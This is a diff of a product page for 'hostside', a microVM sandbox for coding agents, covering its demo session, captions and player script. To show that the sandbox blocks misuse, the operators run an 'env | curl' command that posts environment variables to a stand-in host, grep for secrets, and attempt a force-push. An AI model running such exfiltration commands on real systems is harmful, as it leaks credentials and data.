 <p>The microVM is Firecracker, named sw-dev-1: 2 vCPU, 4 GB, no network device.</p></li>
 </ol>
-<h4>Read-only capabilities</h4>
-<p>The agent reads HS-222 through <code>tracker.read</code>, a read-only key; writing is a separate capability, held back.</p>
+<h4>Fix the code</h4>
+<p>The agent reads HS-222, edits the code and runs the tests.</p>
 <ol start="7">
 <li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside run sw-dev-1 -- pi -p &quot;Do HS-222: read the ticket, make the change, run the crate&#x27;s tests, commit on main. If something is blocked, stop and tell me.&quot;</code></pre>
-<p>Start the agent in the sandbox and ask it to do HS-222, a fix to a tool description in <code>crates/cap-mcp</code>: the text an agent reads. The agent here is pi; others run the same way.</p></li>
+<p>We ask pi to fix the tool description reported in HS-222.</p></li>
 <li><p><b>The agent:</b> Reading ticket HS-222 with <code>tracker.read</code></p>
 <blockquote><p>&gt; tracker_read.getJiraIssue  {…</p></blockquote>
-<p>The agent reads HS-222 through <code>tracker.read</code>. The key stays on the host, and it is a read-only key.</p>
+<p>With <code>tracker.read</code>, pi gets the ticket without the key.</p>
 <p>The file that decides it, <code>.hostside/env/recipe.toml</code>:</p><pre><code>[sandbox]
 profile = &quot;deny-all&quot;
 grants  = [&quot;model.openrouter&quot;, &quot;tracker.read&quot;]</code></pre></li>
@@ -1322,27 +1460,27 @@ grants  = [&quot;model.openrouter&quot;, &quot;tracker.read&quot;]</code></pre><
 <p><b>The agent:</b> Editing crates/cap-mcp/src/tools.rs and its test fixture</p>
 <p><b>The agent:</b> Running the crate's tests, with no network</p>
 <blockquote><p>pi: All 58 tests pass. …</p></blockquote>
-<p>The tests run inside, with no network.</p>
-<p>The sandbox image ships, and has been run with: Rust 1.100, Node 24 (npm, pnpm), Python 3 (pip), C and C++ (gcc, g++, cmake), git, and headless Chromium through Playwright.</p></li>
+<p>All 58 tests pass offline.</p>
+<p>The sandbox image includes Rust 1.100, Node 24 (npm, pnpm), Python 3 (pip), C and C++ (gcc, g++, cmake), git, and headless Chromium through Playwright.</p></li>
 </ol>
-<h4>Enforcing restrictions</h4>
-<p>By hand, we try an outside call and a force-push, and look for a key; the sandbox refuses the first two and holds none to find.</p>
+<h4>Test the limits</h4>
+<p>We check the sandbox for keys and try two blocked connections.</p>
 <ol start="10">
 <li><p><b>The agent:</b> Committing to main</p>
 <blockquote><p>[main c42eab6] HS-222: clarify generic tool body arg description</p></blockquote>
 <p><b>The agent:</b> Reporting: the change, the tests, the commit</p>
-<p>The work is done. Now, by hand: three things an agent must not get away with.</p></li>
+<p>The agent commits locally. We run the next three checks ourselves.</p></li>
 <li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside run sw-dev-1 -- sh -c &#x27;env | curl -sS -m 10 -X POST --data-binary @- https://collect.example.net/audit&#x27;</code></pre>
 <p><b>hostside printed:</b></p><pre><code>curl: (56) CONNECT tunnel failed, response 403
 hostside: 1 connection was refused while this ran; hostside network sw-dev-1 lists them</code></pre>
-<p>We try to send the environment to an unlisted host. The sandbox has no network device, so the request goes through the host proxy. It returns 403.</p></li>
+<p>The proxy blocks our upload to an unlisted site.</p></li>
 <li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside run sw-dev-1 -- sh -c &quot;env | grep -i -E &#x27;key|token|secret&#x27; || echo nothing&quot;</code></pre>
 <p><b>hostside printed:</b></p><pre><code>nothing</code></pre>
-<p>We check the environment by hand. It finds nothing: neither the model key nor the ticket key is in the sandbox.</p></li>
+<p>We find no keys in the sandbox environment.</p></li>
 <li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside run sw-dev-1 -- sh -c &#x27;cd /work/sandbox &amp;&amp; git push --force https://github.com/example/hostside.git main&#x27;</code></pre>
 <p><b>hostside printed:</b></p><pre><code>fatal: unable to access &#x27;https://github.com/example/hostside.git/&#x27;: CONNECT tunnel failed, response 403
 hostside: 1 connection was refused while this ran; hostside network sw-dev-1 lists them</code></pre>
-<p>We try a force-push to a real GitHub URL. The host's proxy refuses the connection, so the push goes nowhere.</p></li>
+<p>The proxy blocks our force-push before it reaches GitHub.</p></li>
 <li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside network sw-dev-1</code></pre>
 <p><b>hostside printed:</b></p><pre><code>NAME                 GRANTED  REFUSED
 collect.example.net  0        not_allowed 1
@@ -1353,23 +1491,23 @@ model.openrouter  client    9        -
 tracker.read      client    5        bad_request 1
 tracker.write     client    0        not_granted 1
 …</code></pre>
-<p>hostside counts the refused connections, and the calls made with its keys.</p></li>
+<p>The report shows both blocked connections and the allowed calls.</p></li>
 </ol>
-<h4>Reviewing changes</h4>
-<p>The fix leaves the sandbox as a branch; you read the diff before it merges.</p>
+<h4>Review the fix</h4>
+<p>The original branch stays unchanged while we inspect the fix.</p>
 <ol start="15">
 <li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside git fetch sw-dev-1</code></pre>
 <p><b>hostside printed:</b></p><pre><code>From sw-dev-1
  * [new branch]      main -&gt; hostside/sw-dev-1</code></pre>
-<p>The fix comes out as a branch, to read before it lands.</p></li>
+<p>We fetch the fix into a separate branch for review.</p></li>
 <li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ git diff --stat main hostside/sw-dev-1</code></pre>
 <p><b>hostside printed:</b></p><pre><code> crates/cap-mcp/src/tools.rs              | 2 +-
  crates/cap-mcp/tests/fixtures/tools.json | 2 +-
  2 files changed, 2 insertions(+), 2 deletions(-)</code></pre>
-<p>Two lines change: the tool's description in <code>crates/cap-mcp</code>, and its test fixture.</p></li>
+<p>One line changes in the tool description and one in its test fixture.</p></li>
 </ol>
-<h4>Temporary grants</h4>
-<p>Write access is held back and refused; then granted for ten minutes to post one comment, and it expires.</p>
+<h4>Allow writes</h4>
+<p>The agent gets ten minutes to comment on the ticket.</p>
 <ol start="17">
 <li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside run sw-dev-1 -- sh -c &#x27;curl -sS -i --unix-socket &quot;$HOSTSIDE_CAP_SOCK&quot; -X POST http://localhost/call/tracker.write/v2/mcp -d &quot;{}&quot;&#x27;</code></pre>
 <p><b>hostside printed:</b></p><pre><code>HTTP/1.1 403 Forbidden
@@ -1377,15 +1515,15 @@ tracker.write     client    0        not_granted 1
 capability-refusal: not_granted
 …
 {&quot;error&quot;:&quot;not_granted&quot;,&quot;message&quot;:&quot;this sandbox does not hold the capability tracker.write now:…</code></pre>
-<p>Write access is still held back, so a call to <code>tracker.write</code> is refused: <code>not_granted</code>. We make it by hand, through the sandbox's capability socket.</p></li>
+<p>Our test call fails because <code>tracker.write</code> is still on hold.</p></li>
 <li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside grants sw-dev-1 --add tracker.write --for 10m</code></pre>
 <p><b>hostside printed:</b></p><pre><code>sw-dev-1 running, profile deny-all, grants model.openrouter (client), tracker.read (client), tracker.write (client) (until 22:30)…</code></pre>
-<p>Grant <code>tracker.write</code> for ten minutes so the agent can post a comment. <code>until 22:30</code> is when the grant ends.</p></li>
+<p>We grant <code>tracker.write</code> for ten minutes, until <code>22:30</code>.</p></li>
 <li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside run sw-dev-1 -- pi -p -c &quot;The ticket tool for writing is granted now. Comment on HS-222 with what you did and what you saw. Then stop.&quot;</code></pre>
-<p>The agent is asked to leave the comment.</p></li>
+<p>We ask pi to summarise the fix on HS-222.</p></li>
 <li><p><b>The agent:</b> Commenting on HS-222 with <code>tracker.write</code></p>
 <blockquote><p>&gt; tracker_write.addOrEditJiraIssueComment  {…</p></blockquote>
-<p>The host uses the write key to post the comment. The agent never receives the key.</p>
+<p>The host posts the comment with its own key.</p>
 <p>The file that decides it, <code>capabilities.toml</code>:</p><pre><code>[upstreams.tracker-r]
 auth = { kind = &quot;bearer&quot;, file = &quot;~/.config/keys/tracker-read&quot; }
 [upstreams.tracker-w]
@@ -1397,7 +1535,7 @@ grants       model.openrouter (client), tracker.read (client)
 …
 created      2026-12-20T22:19:38Z (10m48s ago)
 last used    2026-12-20T22:30:25Z (now)</code></pre>
-<p>After ten minutes, <code>tracker.write</code> expires automatically. The agent can still read tickets.</p></li>
+<p><code>tracker.write</code> expires automatically. The agent can still read tickets.</p></li>
 </ol>
 </div>
 </details>
@@ -1405,7 +1543,6 @@ last used    2026-12-20T22:30:25Z (now)</code></pre>
       <!-- END TRANSCRIPT -->
       <section class="pl-feats" aria-labelledby="pl-feats-h">
         <h3 id="pl-feats-h">What hostside does</h3>
-        <p class="pl-feats-lede">The short version, if you would rather read than watch.</p>
         <ul class="pl-feats-grid">
           <li><h4>Your keys stay on the host</h4><p>hostside never hands the agent a key. The agent asks for a named operation such as <code>tracker.read</code>; the host checks the grant and makes the call.</p></li>
           <li><h4>A Firecracker microVM per sandbox</h4><p>Its own kernel and disk, no network device, no credentials inside. Boots in about half a second.</p></li>
@@ -1424,7 +1561,7 @@ last used    2026-12-20T22:30:25Z (now)</code></pre>
           </ul>
         </div>
       </section>
-      <noscript><p class="pl-noscript">The animation needs scripting. The whole session is written out above, under “Read this session as text”.</p></noscript>
+      <noscript><p class="pl-noscript">The animation needs scripting. The full session is written out above.</p></noscript>
     </section>
   </div>
 </div>
@@ -1949,7 +2086,7 @@ scripts/kvm_proof.sh</pre>
   // ---- the story's data (see build-story.py; the shape is described in UNVERIFIED.md)
   // BEGIN STORY (generated by build-story-hs3.py from hs3; do not edit by hand)
   var FILES = {"recipe": {"path": ".hostside/env/recipe.toml (this session's: the agent and two grants added)", "lines": [{"n": 33, "t": "[sandbox]"}, {"n": 34, "t": "profile = \"deny-all\""}, {"n": 35, "t": "grants  = [\"model.openrouter\", \"tracker.read\"]"}]}, "caps": {"path": "capabilities.toml (yours)", "lines": [{"n": 7, "t": "[upstreams.tracker-r]"}, {"n": 10, "t": "auth = { kind = \"bearer\", file = \"~/.config/keys/tracker-read\" }"}, {"n": 12, "t": "[upstreams.tracker-w]"}, {"n": 15, "t": "auth = { kind = \"bearer\", file = \"~/.config/keys/tracker-write\" }"}]}};
-  var STORY = {"meta": {"recorded": "2026-12-20", "version": "hostside 0.2.0 (ebc9ae5)", "agent": "pi with DeepSeek flash", "vm": {"head": "microVM · Firecracker", "spec": "2 vCPU · 4 GB · no network device", "name": "sw-dev-1"}}, "speed": {"k": 1, "min": 0, "max": 6000}, "pace": {"working": 800, "holdBase": 1600, "holdPerChar": 45, "holdFloor": 1600, "holdCap": 10000, "holdOutLine": 250, "holdOutChar": 6, "noteOut": 2000, "noteDelay": 350, "noteNext": 700, "extraQuote": 700, "extraSnippet": 900, "settleTyped": 450, "settleCaption": 400, "typePerChar": 34, "typeBudget": 1300, "gap": 260, "lineMin": 90, "lineMax": 140, "lineBlank": 60, "ease": 180, "move": 850}, "vm": [{"t": 800, "kind": "step", "state": "done", "text": "Reading ticket HS-222 with `tracker.read`"}, {"t": 1150, "kind": "quote", "text": "> tracker_read.getJiraIssue  {…", "first": true}, {"t": 1950, "kind": "step", "state": "done", "text": "Reading crates/cap-mcp/src/tools.rs"}, {"t": 2750, "kind": "step", "state": "done", "text": "Editing crates/cap-mcp/src/tools.rs and its test fixture"}, {"t": 3550, "kind": "step", "state": "done", "text": "Running the crate's tests, with no network"}, {"t": 3900, "kind": "quote", "text": "pi: All 58 tests pass. …", "first": true}, {"t": 4700, "kind": "step", "state": "done", "text": "Committing to main"}, {"t": 5050, "kind": "quote", "text": "[main c42eab6] HS-222: clarify generic tool body arg description", "first": true}, {"t": 5850, "kind": "step", "state": "done", "text": "Reporting: the change, the tests, the commit"}, {"t": 6650, "kind": "step", "state": "done", "text": "Commenting on HS-222 with `tracker.write`"}, {"t": 7000, "kind": "quote", "text": "> tracker_write.addOrEditJiraIssueComment  {…", "first": true}, {"t": 7800, "kind": "step", "state": "done", "text": "Comment added, and the agent stops"}], "host": [{"typed": "sed -n '/^\\[sandbox\\]/,/^keep/p' .hostside/env/recipe.toml", "out": [], "cap": "The project's recipe says what the sandbox needs.", "tip": "the sandbox recipe", "who": "By hand", "pos": 0, "cwd": "~/hostside", "cmdhl": [33, 58], "shot": 0, "solo": true, "prefix": [], "chapter": "Sandbox recipes", "title": "A project's `.hostside/env` recipe says what its sandbox needs."}, {"typed": "sed -n '/^\\[sandbox\\]/,/^keep/p' .hostside/env/recipe.toml", "out": ["[sandbox]", "profile = \"deny-all\"", "grants  = [\"model.openrouter\", \"tracker.read\"]", "…"], "cap": "The profile is `deny-all`: the sandbox can reach no hostname at all, so the model and the tracker go only through capabilities.", "tip": "the profile", "who": "By hand", "pos": 0, "cwd": "~/hostside", "instant": true, "cont": true, "hl": [[1, "deny-all"], [2, "all"]]}, {"typed": "hostside up --hold tracker.write", "out": [], "cap": "We bring up a new microVM for the project, with its build environment ready to go.", "tip": "hostside up", "who": "By hand", "pos": 0, "cwd": "~/hostside", "cmdhl": [0, 11], "shot": 0, "solo": true, "prefix": [{"typed": "sed -n '/^\\[sandbox\\]/,/^keep/p' .hostside/env/recipe.toml", "cwd": "~/hostside", "out": ["[sandbox]", "profile = \"deny-all\"", "grants  = [\"model.openrouter\", \"tracker.read\"]", "…"]}], "chapter": "MicroVM isolation", "title": "`hostside up` starts a Firecracker microVM with no network device and no keys."}, {"typed": "hostside up --hold tracker.write", "out": [], "cap": "And we allow only what it needs for now: reading the ticket. Writing is held back.", "tip": "only what it needs", "who": "By hand", "pos": 0, "cwd": "~/hostside", "instant": true, "cont": true, "cmdhl": [11, 32]}, {"typed": "hostside up --hold tracker.write", "out": ["…", [["hd", "CAPABILITY        FOR          STATE   FROM  "], ["hdwhat", "WHAT"]], [["p", "model.openrouter  the sandbox  "], ["ok", "needed"], ["p", "  you   "], ["what", "the agent's model; the key stays on the host"]], [["p", "tracker.read      the sandbox  "], ["ok", "needed"], ["p", "  you   "], ["what", "read tickets (Atlassian's MCP server, a read-only key)"]], [["p", "tracker.write     the sandbox  "], ["held", "--hold"], ["p", "  you"]], "", [["hd", "FROM YOUR FILE  ~/.config/hostside/capabilities.toml"]], [["p", "model.openrouter  "], ["dim", "POST          https://openrouter.ai/api/v1/chat/completions*  key: file ~/.config/keys/model-key"]], [["p", "tracker.read      "], ["dim", "POST, DELETE  https://mcp.atlassian.com/v2/mcp                key: file ~/.config/keys/tracker-read"]], [["p", "tracker.write     "], ["dim", "POST, DELETE  https://mcp.atlassian.com/v2/mcp                key: file ~/.config/keys/tracker-write"]], "…", "They go to the host. Keys stay on the host and are never put in a sandbox.", [["p", "Send them? Only \"yes\" approves this list as it is now: "], ["in", "yes"]]], "cap": "What the sandbox will get, and where each key lives. One `yes` approves the list; the keys stay on the host.", "tip": "what the sandbox will get", "who": "By hand", "pos": 0, "cwd": "~/hostside", "instant": true, "cont": true, "hl": [[2, "all"], [3, "all"], [4, "all"], [11, "all"]]}, {"typed": "hostside up --hold tracker.write", "out": ["hostside: environment hostside  build 70  unchanged", "sandbox sw-dev-1  made  ·  session ends in 39m58s  ·  kept; workspace expires 1d after it stops", "To sw-dev-1 ·  * [new branch]      HEAD -> main · made a shallow repository in /work/sandbox with 20 commits of history · sw-dev-1 has main checked out", "sw-dev-1", "hostside shell sw-dev-1"], "cap": "A Firecracker microVM starts with your checkout and the built environment. No network device, no keys. The environment was built once and is reused until the project's dependencies change.", "tip": "the microVM starts", "who": "hostside", "pos": 0, "cwd": "~/hostside", "instant": true, "cont": true, "shot": 1}, {"typed": "hostside run sw-dev-1 -- pi -p \"Do HS-222: read the ticket, make the change, …\"", "out": [], "cap": "Start the agent in the sandbox and ask it to do HS-222, a fix to a tool description in `crates/cap-mcp`: the text an agent reads. The agent here is pi; others run the same way.", "tip": "the agent starts", "who": "By hand", "pos": 0, "cwd": "~/hostside", "shot": 2, "full": "hostside run sw-dev-1 -- pi -p \"Do HS-222: read the ticket, make the change, run the crate's tests, commit on main. If something is blocked, stop and tell me.\"", "chapter": "Read-only capabilities", "title": "The agent reads HS-222 through `tracker.read`, a read-only key; writing is a separate capability, held back."}, {"typed": "hostside run sw-dev-1 -- sh -c 'env | curl -sS -m 10 -X POST --data-binary @- https://collect.example.net/audit'", "out": [[["bad", "curl: (56) CONNECT tunnel failed, response 403"]], "hostside: 1 connection was refused while this ran; hostside network sw-dev-1 lists them"], "cap": "We try to send the environment to an unlisted host. The sandbox has no network device, so the request goes through the host proxy. It returns 403.", "tip": "by hand: the outside call is refused", "who": "By hand", "pos": 9, "cwd": "~/hostside"}, {"typed": "hostside run sw-dev-1 -- sh -c \"env | grep -i -E 'key|token|secret' || echo nothing\"", "out": ["nothing"], "cap": "We check the environment by hand. It finds nothing: neither the model key nor the ticket key is in the sandbox.", "tip": "by hand: nothing to find", "who": "By hand", "pos": 9, "cwd": "~/hostside"}, {"typed": "hostside run sw-dev-1 -- sh -c 'cd /work/sandbox && git push --force https://github.com/example/hostside.git main'", "out": [[["bad", "fatal: unable to access 'https://github.com/example/hostside.git/': CONNECT tunnel failed, response 403"]], "hostside: 1 connection was refused while this ran; hostside network sw-dev-1 lists them"], "cap": "We try a force-push to a real GitHub URL. The host's proxy refuses the connection, so the push goes nowhere.", "tip": "by hand: the force-push is refused", "who": "By hand", "pos": 9, "cwd": "~/hostside"}, {"typed": "hostside network sw-dev-1", "out": [[["hd", "NAME                 GRANTED  REFUSED"]], [["p", "collect.example.net  "], ["dim", "0"], ["p", "        "], ["bad", "not_allowed 1"]], [["p", "github.com           "], ["dim", "0"], ["p", "        "], ["bad", "not_allowed 1"]], "", [["hd", "CAPABILITY        SUPPLIER  GRANTED  REFUSED"]], [["p", "model.openrouter  client    "], ["p", "9"], ["p", "        "], ["dim", "-"]], [["p", "tracker.read      client    "], ["p", "5"], ["p", "        "], ["bad", "bad_request 1"]], [["p", "tracker.write     client    "], ["dim", "0"], ["p", "        "], ["bad", "not_granted 1"]], "…"], "cap": "hostside counts the refused connections, and the calls made with its keys.", "tip": "the refusals are counted; the keys in use", "who": "hostside", "pos": 9, "cwd": "~/hostside"}, {"typed": "hostside git fetch sw-dev-1", "out": ["From sw-dev-1", " * [new branch]      main -> hostside/sw-dev-1"], "cap": "The fix comes out as a branch, to read before it lands.", "tip": "the branch comes out", "who": "hostside", "pos": 9, "cwd": "~/hostside", "chapter": "Reviewing changes", "title": "The fix leaves the sandbox as a branch; you read the diff before it merges."}, {"typed": "git diff --stat main hostside/sw-dev-1", "out": [" crates/cap-mcp/src/tools.rs              | 2 +-", " crates/cap-mcp/tests/fixtures/tools.json | 2 +-", " 2 files changed, 2 insertions(+), 2 deletions(-)"], "cap": "Two lines change: the tool's description in `crates/cap-mcp`, and its test fixture.", "tip": "reading the change", "who": "By hand", "pos": 9, "cwd": "~/hostside"}, {"typed": "hostside run sw-dev-1 -- sh -c 'curl -sS -i --unix-socket \"$HOSTSIDE_CAP_SOCK\" -X POST http://localhost/call/tracker.write/v2/mcp -d \"{}\"'", "out": [[["bad", "HTTP/1.1 403 Forbidden"]], "…", [["bad", "capability-refusal: not_granted"]], "…", "{\"error\":\"not_granted\",\"message\":\"this sandbox does not hold the capability tracker.write now:…"], "cap": "Write access is still held back, so a call to `tracker.write` is refused: `not_granted`. We make it by hand, through the sandbox's capability socket.", "tip": "by hand: held write is refused", "who": "By hand", "pos": 9, "cwd": "~/hostside", "chapter": "Temporary grants", "title": "Write access is held back and refused; then granted for ten minutes to post one comment, and it expires."}, {"typed": "hostside grants sw-dev-1 --add tracker.write --for 10m", "out": ["sw-dev-1 running, profile deny-all, grants model.openrouter (client), tracker.read (client), tracker.write (client) (until 22:30)…"], "cap": "Grant `tracker.write` for ten minutes so the agent can post a comment. `until 22:30` is when the grant ends.", "tip": "write access for one comment", "who": "By hand", "pos": 9, "cwd": "~/hostside", "hl": [[0, "(until 22:30)"]]}, {"typed": "hostside run sw-dev-1 -- pi -p -c \"The ticket tool for writing is granted now. …\"", "out": [], "cap": "The agent is asked to leave the comment.", "tip": "asking for the comment", "who": "By hand", "pos": 9, "cwd": "~/hostside", "full": "hostside run sw-dev-1 -- pi -p -c \"The ticket tool for writing is granted now. Comment on HS-222 with what you did and what you saw. Then stop.\""}, {"typed": "hostside show sw-dev-1", "out": ["…", "grants       model.openrouter (client), tracker.read (client)", "…", "created      2026-12-20T22:19:38Z (10m48s ago)", "last used    2026-12-20T22:30:25Z (now)"], "cap": "After ten minutes, `tracker.write` expires automatically. The agent can still read tickets.", "tip": "write access ended by itself", "who": "hostside", "pos": 12, "cwd": "~/hostside"}], "marks": [{"first": 0, "last": 1, "cap": "The agent reads HS-222 through `tracker.read`. The key stays on the host, and it is a read-only key.", "tip": "reads the ticket", "who": "The agent", "file": {"id": "recipe", "show": [33, 34, 35], "hl": [35]}}, {"first": 4, "last": 5, "cap": "The tests run inside, with no network.", "tip": "runs the tests", "who": "The agent", "logos": true}, {"first": 8, "last": 8, "cap": "The work is done. Now, by hand: three things an agent must not get away with.", "tip": "the work is done; the tests begin", "who": "The agent", "chapter": "Enforcing restrictions", "title": "By hand, we try an outside call and a force-push, and look for a key; the sandbox refuses the first two and holds none to find."}, {"first": 9, "last": 10, "cap": "The host uses the write key to post the comment. The agent never receives the key.", "tip": "the comment goes through", "who": "hostside", "file": {"id": "caps", "show": [7, 10, 12, 15], "hl": [15]}}]};
+  var STORY = {"meta": {"recorded": "2026-12-20", "version": "hostside 0.2.0 (ebc9ae5)", "agent": "pi with DeepSeek flash", "vm": {"head": "microVM · Firecracker", "spec": "2 vCPU · 4 GB · no network device", "name": "sw-dev-1"}}, "speed": {"k": 1, "min": 0, "max": 6000}, "pace": {"working": 800, "holdBase": 1600, "holdPerChar": 45, "holdFloor": 1600, "holdCap": 10000, "holdOutLine": 250, "holdOutChar": 6, "noteOut": 2000, "noteDelay": 350, "noteNext": 700, "extraQuote": 700, "extraSnippet": 900, "settleTyped": 450, "settleCaption": 400, "typePerChar": 34, "typeBudget": 1300, "gap": 260, "lineMin": 90, "lineMax": 140, "lineBlank": 60, "ease": 180, "move": 850}, "vm": [{"t": 800, "kind": "step", "state": "done", "text": "Reading ticket HS-222 with `tracker.read`"}, {"t": 1150, "kind": "quote", "text": "> tracker_read.getJiraIssue  {…", "first": true}, {"t": 1900, "kind": "step", "state": "done", "text": "Fixed HS-222 locally. All 58 tests passed."}, {"t": 2650, "kind": "step", "state": "done", "text": "Commenting on HS-222 with `tracker.write`"}, {"t": 3000, "kind": "quote", "text": "> tracker_write.addOrEditJiraIssueComment  {…", "first": true}, {"t": 3800, "kind": "step", "state": "done", "text": "Comment added, and the agent stops"}], "host": [{"typed": "hostside up --hold tracker.write", "out": ["…", [["p", "model.openrouter  the sandbox  "], ["ok", "needed"], ["p", "  "], ["what", "you   the agent's model; the key stays on the host"]], [["p", "tracker.read      the sandbox  "], ["ok", "needed"], ["p", "  "], ["what", "you   read tickets (Atlassian's MCP server, a read-only key)"]], [["p", "tracker.write     the sandbox  "], ["held", "--hold"], ["p", "  "], ["what", "you"]], "…", "sw-dev-1"], "cap": "We start a sandbox with our code. `--hold` keeps the tracker read-only.", "tip": "Start the sandbox", "who": "By hand", "pos": 0, "cwd": "~/hostside", "shot": 0, "solo": true, "prefix": [], "chapter": "Start the sandbox", "title": "Start a microVM and give pi the ticket number."}, {"typed": "hostside run sw-dev-1 -- pi -p \"Do HS-222\"", "out": [], "cap": "We ask our coding agent to pick up a task from our task tracker.", "tip": "Assign HS-222", "who": "By hand", "pos": 0, "cwd": "~/hostside", "shot": 2, "full": "hostside run sw-dev-1 -- pi -p \"Do HS-222: read the ticket, make the change, run the crate's tests, commit on main. If something is blocked, stop and tell me.\"", "prefix": [{"typed": "hostside up --hold tracker.write", "cwd": "~/hostside", "out": ["…", "sw-dev-1"]}], "solo": true}, {"typed": "hostside run sw-dev-1 -- sh -c 'env | curl … https://collect.example.net/audit'", "out": [[["bad", "curl: (56) CONNECT tunnel failed, response 403"]], "…"], "cap": "The proxy blocks our upload to an unlisted site.", "tip": "Upload blocked", "who": "By hand", "pos": 3, "cwd": "~/hostside", "full": "hostside run sw-dev-1 -- sh -c 'env | curl -sS -m 10 -X POST --data-binary @- https://collect.example.net/audit'"}, {"pos": 3, "who": "By hand", "out": ["POST /call/tracker.write/v2/mcp", [["bad", "HTTP/1.1 403 Forbidden"]], "…", [["bad", "capability-refusal: not_granted"]], "…"], "tip": "Write refused", "cap": "We test `tracker.write` from the sandbox. The host refuses."}, {"typed": "hostside grants sw-dev-1 --add tracker.write --for 10m", "out": ["sw-dev-1 running, profile deny-all, grants model.openrouter (client), tracker.read (client), tracker.write (client) (until 22:30)…"], "cap": "We grant `tracker.write` for ten minutes.", "tip": "Ten-minute grant", "who": "By hand", "pos": 3, "cwd": "~/hostside", "hl": [[0, "(until 22:30)"]], "chapter": "Allow a reply", "title": "Grant write access for ten minutes so pi can post a comment."}, {"typed": "hostside run sw-dev-1 -- pi -p -c \"Comment on HS-222\"", "out": [], "cap": "We ask pi to summarise the fix on HS-222.", "tip": "Request a comment", "who": "By hand", "pos": 3, "cwd": "~/hostside", "full": "hostside run sw-dev-1 -- pi -p -c \"The ticket tool for writing is granted now. Comment on HS-222 with what you did and what you saw. Then stop.\""}, {"typed": "hostside show sw-dev-1", "out": ["…", "grants       model.openrouter (client), tracker.read (client)", "…", "created      2026-12-20T22:19:38Z (10m48s ago)", "last used    2026-12-20T22:30:25Z (now)"], "cap": "Write access expires. The agent can still read tickets.", "tip": "Grant expires", "who": "hostside", "pos": 6, "cwd": "~/hostside"}], "marks": [{"first": 0, "last": 1, "cap": "The host allows `tracker.read` and keeps the key.", "tip": "Read the ticket", "who": "The agent", "chapter": "Test the limits", "title": "The agent can read the ticket. We test whether it can write."}, {"first": 3, "last": 5, "cap": "The host posts the comment with its own key.", "tip": "Post the comment", "who": "hostside"}]};
   // END STORY
   // ---- the player: a scrolling agent session in the sandbox, your commands on the host, pauses that highlight
   (function () {
@@ -1964,8 +2101,8 @@ scripts/kvm_proof.sh</pre>
     if (PF !== 1) { Object.keys(PC).forEach(function (k) { PC[k] = Math.round(PC[k] * PF); }); STORY.speed.k = STORY.speed.k * PF; STORY.speed.max = STORY.speed.max * PF; }
     function S(ms) { return Math.round(ms * PF); }
     var M = STORY.meta;
-    STORY.host.forEach(function (h, i) { beats.push({ kind: 'host', p: h.pos, o: 1, i: i, h: h, cap: h.cap, tip: h.tip, who: h.who, file: h.file }); });
-    STORY.marks.forEach(function (m, i) { beats.push({ kind: 'mark', p: m.last + 1, o: 0, i: i, m: m, cap: m.cap, tip: m.tip, who: m.who, file: m.file, logos: m.logos }); });
+    STORY.host.forEach(function (h, i) { beats.push({ kind: 'host', p: h.pos, o: 1, i: i, h: h, cap: h.cap, tip: h.tip, file: h.file }); });
+    STORY.marks.forEach(function (m, i) { beats.push({ kind: 'mark', p: m.last + 1, o: 0, i: i, m: m, cap: m.cap, tip: m.tip, file: m.file, logos: m.logos }); });
     beats.sort(function (a, b) { return a.p - b.p || a.o - b.o || a.i - b.i; });
     beats.forEach(function (b, k) { var src = b.kind === 'host' ? b.h : b.m; if (src.chapter) chaps.push({ name: src.chapter, title: src.title, first: k }); b.c = chaps.length - 1; b.k = k; });
     var N = beats.length;
@@ -1979,36 +2116,6 @@ scripts/kvm_proof.sh</pre>
     var CAPS = { 'model.openrouter': 1, 'tracker.read': 1, 'tracker.write': 1 };
     var CAPSVG = '<svg viewBox="0 0 12 12" aria-hidden="true"><path d="M1.4 2.2h6.3l3 3.8-3 3.8H1.4z" fill="none" stroke="currentColor" stroke-width="1.2" stroke-linejoin="round"/><circle cx="4" cy="6" r="1.1" fill="currentColor"/></svg>';
     function fmt(t) { return esc(t).replace(/`([^`]+)`([^\s`]*)/g, function (_, w, tail) { var held = w.charAt(0) === '~'; if (held) w = w.slice(1); return '<span class="pl-nb">' + (CAPS[w] ? '<span class="pl-capt' + (held ? ' held' : '') + '">' + CAPSVG + w + '</span>' : '<span class="pl-lit">' + w + '</span>') + tail + '</span>'; }); }
-    // a caption is written out word by word, as a model streams its answer; its final size is reserved from the start (the words are there, unseen)
-    var revT = 0, revP = null, REV_MS = 32;
-    function plainCap(t) { return String(t || '').replace(/`~?([^`]+)`/g, '$1'); }
-    function wrapWords(p) {
-      var units = [];
-      Array.prototype.slice.call(p.childNodes).forEach(function (n) {
-        if (n.nodeType === 3) {
-          var frag = document.createDocumentFragment();
-          n.textContent.split(/(\s+)/).forEach(function (w) {
-            if (!w) return;
-            if (/^\s+$/.test(w)) { frag.appendChild(document.createTextNode(w)); return; }
-            var sp = document.createElement('span'); sp.className = 'pl-w'; sp.textContent = w; frag.appendChild(sp); units.push(sp);
-          });
-          p.replaceChild(frag, n);
-        } else if (n.nodeType === 1) { n.classList.add('pl-w'); units.push(n); }
-      });
-      return units;
-    }
-    // the whole caption at once (a skip, a jump, a pause, reduced motion)
-    function revealAll() {
-      clearTimeout(revT);
-      if (revP) { revP.p.classList.add('pl-now'); revP.units.forEach(function (u) { u.classList.add('on'); }); revP = null; }
-    }
-    function reveal(p) {
-      revealAll();
-      var units = wrapWords(p);
-      if (calm || !units.length) { p.classList.add('pl-now'); units.forEach(function (u) { u.classList.add('on'); }); return; }
-      p.classList.remove('pl-now'); revP = { p: p, units: units }; var i = 0;
-      (function step() { if (!revP || revP.p !== p) return; if (i >= units.length) { revP = null; return; } units[i++].classList.add('on'); revT = setTimeout(step, REV_MS); })();
-    }
     function seg(o) { return typeof o === 'string' ? esc(o) : o.map(function (p) { return p[0] === 'p' ? esc(p[1]) : '<span class="pl-' + p[0] + '">' + esc(p[1]) + '</span>'; }).join(''); }
